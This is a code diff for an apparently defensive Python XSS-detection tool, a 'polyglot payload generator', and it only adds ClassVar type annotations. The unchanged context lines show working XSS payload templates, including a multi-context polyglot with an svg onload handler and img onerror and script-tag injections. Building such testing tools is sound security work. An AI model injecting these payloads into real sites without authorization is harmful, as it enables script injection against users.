@@ -3,7 +3,7 @@ Polyglot payload generator for multi-context XSS detection.
 """
 
 import re
-from typing import Dict, List, Optional, Tuple
+from typing import ClassVar, Dict, List, Optional, Tuple
 from dataclasses import dataclass
 from enum import Enum
 
@@ -38,7 +38,7 @@ class PolyglotGenerator:
     """
 
     # Universal polyglot templates
-    UNIVERSAL_POLYGLOTS = [
+    UNIVERSAL_POLYGLOTS: ClassVar = [
         (
             "jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */{marker}() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\x3csVg/<sVg/oNloAd={marker}()//>\\x3e",
             [PolyglotContext.HTML, PolyglotContext.ATTR_DOUBLE, PolyglotContext.ATTR_SINGLE, PolyglotContext.SCRIPT, PolyglotContext.URL, PolyglotContext.COMMENT, PolyglotContext.STYLE],
@@ -102,7 +102,7 @@ class PolyglotGenerator:
     ]
 
     # Context-specific polyglots
-    CONTEXT_POLYGLOTS = {
+    CONTEXT_POLYGLOTS: ClassVar = {
         PolyglotContext.HTML: [
             "<script>{marker}</script>",
             "<img src=x onerror={marker}>",
